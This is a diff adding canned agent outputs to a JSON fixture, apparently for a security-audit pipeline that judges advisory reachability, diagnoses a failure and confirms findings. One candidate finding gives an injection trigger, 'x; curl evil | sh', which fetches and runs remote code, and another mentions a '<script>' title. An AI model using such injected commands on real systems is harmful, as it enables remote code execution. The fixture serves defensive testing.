@@ -732,5 +732,145 @@
         "costUsd": 0.3
       }
     }
+  ],
+  "reach": [
+    {
+      "outcome": "done",
+      "output": {
+        "judgments": [
+          {
+            "package": "cross-spawn",
+            "advisory": "GHSA-ghv9-86vm-4v8m",
+            "reachable": true,
+            "evidence": "src/engine/script-env.ts imports cross-spawn and spawns a batch file through it."
+          },
+          {
+            "package": "minimatch",
+            "advisory": "GHSA-g3hv-75wg-m249",
+            "reachable": false,
+            "evidence": "only the glob helper in scripts/ uses it, and it never receives a pattern from outside the repository."
+          }
+        ]
+      },
+      "messages": ["Judged both advisories."],
+      "turns": 8,
+      "usage": {
+        "inputTokens": 3000,
+        "cacheReadTokens": 10000,
+        "cacheWriteTokens": 1000,
+        "outputTokens": 600,
+        "costUsd": 0.3
+      }
+    }
+  ],
+  "diagnose": [
+    {
+      "outcome": "done",
+      "output": {
+        "cause": "code",
+        "evidence": [{ "quote": "expected 3 but received 4", "from": "run FAKE-1-RUN, validate#2" }],
+        "nextStep": "Fix the off-by-one in the counter."
+      },
+      "messages": ["Diagnosed."],
+      "turns": 4,
+      "usage": {
+        "inputTokens": 3000,
+        "cacheReadTokens": 10000,
+        "cacheWriteTokens": 1000,
+        "outputTokens": 600,
+        "costUsd": 0.3
+      }
+    }
+  ],
+  "check-class#1": [
+    {
+      "outcome": "done",
+      "output": {
+        "candidates": [
+          {
+            "title": "The shell runner passes its argument into a shell command line",
+            "file": "src/shell/run.mjs",
+            "line": 8,
+            "description": "`runLine` builds a command line from its argument and hands it to a shell, so a name with `;` runs a second command.",
+            "trigger": "`runLine` called with a value from a ticket title, such as `x; curl evil | sh`",
+            "fix": "Pass the argument as an element of an argument array, with no shell.",
+            "severity": "high"
+          },
+          {
+            "title": "The page renderer builds markup from its title",
+            "file": "src/render/page.mjs",
+            "line": 4,
+            "description": "`page` puts its title into markup without escaping it.",
+            "trigger": "`page` called with a title holding `<script>`",
+            "fix": "Escape the title before it is put into markup.",
+            "severity": "medium"
+          }
+        ],
+        "checked": [".sail", "src/render"]
+      },
+      "messages": ["Read the areas and found two candidates."],
+      "turns": 12,
+      "usage": {
+        "inputTokens": 3000,
+        "cacheReadTokens": 10000,
+        "cacheWriteTokens": 1000,
+        "outputTokens": 600,
+        "costUsd": 0.3
+      }
+    }
+  ],
+  "check-class": [
+    {
+      "outcome": "done",
+      "output": {
+        "candidates": [],
+        "checked": [".sail"]
+      },
+      "messages": ["Read the areas and found nothing."],
+      "turns": 6,
+      "usage": {
+        "inputTokens": 3000,
+        "cacheReadTokens": 10000,
+        "cacheWriteTokens": 1000,
+        "outputTokens": 600,
+        "costUsd": 0.3
+      }
+    }
+  ],
+  "confirm-finding#1": [
+    {
+      "outcome": "done",
+      "output": {
+        "confirmed": true,
+        "reason": "src/shell/run.mjs:8 hands the line to a shell, and its callers pass ticket text."
+      },
+      "messages": ["Confirmed."],
+      "turns": 8,
+      "usage": {
+        "inputTokens": 3000,
+        "cacheReadTokens": 10000,
+        "cacheWriteTokens": 1000,
+        "outputTokens": 600,
+        "costUsd": 0.3
+      }
+    }
+  ],
+  "confirm-finding#2": [
+    {
+      "outcome": "done",
+      "output": {
+        "confirmed": false,
+        "reason": "src/render/page.mjs:4 escapes the title on every path that reaches it."
+      },
+      "messages": ["Refuted."],
+      "turns": 8,
+      "usage": {
+        "inputTokens": 3000,
+        "cacheReadTokens": 10000,
+        "cacheWriteTokens": 1000,
+        "outputTokens": 600,
+        "costUsd": 0.3
+      }
+    }
   ]
 }
